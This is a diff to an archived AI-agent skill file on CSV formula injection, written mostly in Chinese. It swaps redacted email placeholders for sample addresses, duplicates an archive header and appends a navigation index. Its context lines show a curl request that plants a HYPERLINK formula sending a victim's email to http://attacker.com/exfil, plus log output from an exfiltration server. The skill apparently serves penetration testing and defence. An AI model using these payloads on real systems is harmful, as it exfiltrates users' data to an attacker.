@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/csv-formula-injection/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/csv-formula-injection/SKILL.md on 2026-10-21 -->
+
 ---
 name: csv-formula-injection
 description: >-
@@ -7,6 +9,9 @@ description: >-
   exports user-controlled data to CSV, TSV, XLSX, or other spreadsheet formats
   that downstream users open in Excel, LibreOffice, or Google Sheets.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/csv-formula-injection`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/csv-formula-injection/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/csv-formula-injection`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/csv-formula-injection/…')`，不要相对 `references/legacy/` 解析。
 
@@ -385,8 +390,8 @@ curl -i "http://target.com/api/users/export?format=csv"
 curl -s "http://target.com/api/users/export?format=csv" | head -5
 # 输出示例:
 # id,username,email,notes,created_at
-# 1,admin,<EMAIL-REDACTED>,管理员账号,2024-01-01
-# 2,user1,<EMAIL-REDACTED>,普通用户,2024-01-02
+# 1,admin,admin@target.com,管理员账号,2024-01-01
+# 2,user1,user1@target.com,普通用户,2024-01-02
 
 # 确认 notes 字段是用户可控的（用户可编辑备注）
 ```
@@ -431,7 +436,7 @@ curl -i -X PUT "http://target.com/api/users/profile" \
   -d '{"notes": "=HYPERLINK(\"http://attacker.com/exfil?data=\"&C2,\"点击查看详情\")"}'
 # 当管理员打开 CSV 时:
 # - C2 引用同行第 3 列（email）
-# - HYPERLINK 生成链接: http://attacker.com/exfil?data=<EMAIL-REDACTED>
+# - HYPERLINK 生成链接: http://attacker.com/exfil?data=admin@target.com
 # - 管理员点击链接 → email 被发送到攻击者服务器
 
 # 窃取多列数据（拼接）
@@ -494,8 +499,8 @@ HTTPServer(("0.0.0.0", 8080), ExfilHandler).serve_forever()
 python3 /data/user/work/exfil_server.py
 
 # 当管理员打开 CSV 时，日志将显示:
-# [+] 收到数据: {'data': ['<EMAIL-REDACTED>']}
-# [+] 收到数据: {'u': ['admin'], 'e': ['<EMAIL-REDACTED>'], 'd': ['1']}
+# [+] 收到数据: {'data': ['admin@target.com']}
+# [+] 收到数据: {'u': ['admin'], 'e': ['admin@target.com'], 'd': ['1']}
 ```
 
 **步骤 5：绕过 HYPERLINK 过滤**
@@ -1663,3 +1668,20 @@ Output: '=1+1   OR   \t=1+1   OR   (empty prefix) with escaped quotes per RFC 41
 ```
 
 **Note**: when correlating business exports, reports, and API export parameters, combine with injection, business-logic, and API-security skills.
+
+## 壳层新增（2026-11-21 同步）
+
+## 全文导航（已拆分）
+主卡保留前 10 节；其余 10 节在 `references/full.md`：
+- 10. 2026 EMERGING TECHNIQUES
+- PRACTICAL ATTACK CHAINS (2026)
+- 外部库增量（2026-10-11 分享包）
+- 真源
+- 0. QUICK START
+- 1. DDE INJECTION (EXCEL / LIBREOFFICE)
+- 2. OBFUSCATION
+- 3. GOOGLE SHEETS
+- 4. TESTING METHODOLOGY
+- 5. DEFENSE
+加载：`skill_view(name='csv-formula-injection', file_path='references/full.md')`
+> 全文较大（44893 字符），已分 3 片：`references/parts/index.md`（每片约 12KB）。整包仍可读 `references/full.md`。
